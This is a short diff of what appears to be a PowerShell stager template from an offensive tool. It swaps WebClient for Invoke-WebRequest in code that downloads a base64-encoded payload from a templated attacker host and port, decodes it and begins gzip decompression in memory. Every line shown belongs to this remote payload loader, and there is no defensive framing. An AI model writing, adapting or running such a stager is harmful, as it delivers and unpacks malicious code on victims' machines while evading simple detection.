@@ -1,6 +1,5 @@
-$data = (New-Object System.Net.WebClient).DownloadData('http://{http_ip}:{http_port}/{payload_file}');
-$base64String = [System.Text.Encoding]::UTF8.GetString($data);
-$decodedBytes = [Convert]::FromBase64String($base64String);
+$data = (Invoke-WebRequest -Uri "http://{http_ip}:{http_port}/{payload_file}" -UseBasicParsing).Content;
+$decodedBytes = [Convert]::FromBase64String($data);
 $inputStream = New-Object System.IO.MemoryStream(, $decodedBytes);
 $gzipStream = New-Object System.IO.Compression.GzipStream($inputStream, [System.IO.Compression.CompressionMode]::Decompress);
 $decompressedStream = New-Object System.IO.MemoryStream;
